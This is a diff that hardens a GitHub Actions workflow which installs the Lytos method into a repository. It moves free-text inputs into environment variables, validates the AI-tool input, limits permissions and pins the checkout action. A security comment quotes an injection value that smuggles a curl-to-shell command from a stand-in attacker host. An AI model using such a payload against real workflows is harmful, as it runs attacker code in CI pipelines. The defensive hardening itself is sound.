@@ -8,6 +8,12 @@
 # - Creates the .lytos/ directory structure
 # - Creates CLAUDE.md at the root
 # - Commits everything
+#
+# SECURITY: the two inputs are free text. They reach the shell only through `env:`
+# and are always quoted ("$PROJECT_NAME"). Never write ${{ ... }} inside a `run:`
+# block: GitHub expands it *before* the shell parses the line, so a value such as
+#   x"; curl https://evil.example | sh; "
+# would run as code. Passing it through an environment variable keeps it data.
 
 name: Add Lytos
 
@@ -19,15 +25,19 @@ on:
         required: true
         default: 'My Project'
       ai_tool:
-        description: 'AI tool (claude, cursor, or none)'
+        description: 'AI tool (claude, cursor, openai, or none)'
         required: false
         default: 'claude'
+
+# This workflow pushes a commit, so it needs write access to the contents — and nothing else.
+permissions:
+  contents: write
 
 jobs:
   init:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4
+      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4
 
       - name: Check if Lytos already exists
         run: |
@@ -36,15 +46,32 @@ jobs:
             exit 1
           fi
 
+      - name: Validate inputs
+        env:
+          AI_TOOL: ${{ github.event.inputs.ai_tool }}
+        run: |
+          case "$AI_TOOL" in
+            ""|claude|cursor|openai|none) ;;
+            *)
+              echo "::error::ai_tool must be one of: claude, cursor, openai, none (or empty)"
+              exit 1
+              ;;
+          esac
+
       - name: Download and run installer
+        env:
+          PROJECT_NAME: ${{ github.event.inputs.project_name }}
+          AI_TOOL: ${{ github.event.inputs.ai_tool }}
         run: |
           curl -fsSL https://raw.githubusercontent.com/getlytos/lytos-method/main/install.sh -o /tmp/install.sh
-          bash /tmp/install.sh --name "${{ github.event.inputs.project_name }}" --tool "${{ github.event.inputs.ai_tool }}"
+          bash /tmp/install.sh --name "$PROJECT_NAME" --tool "$AI_TOOL"
 
       - name: Commit
+        env:
+          PROJECT_NAME: ${{ github.event.inputs.project_name }}
         run: |
           git config user.name "Lytos"
           git config user.email "noreply@lytos.dev"
           git add -A
-          git commit -m "feat: add Lytos (${{ github.event.inputs.project_name }})"
+          git commit -m "feat: add Lytos ($PROJECT_NAME)"
           git push
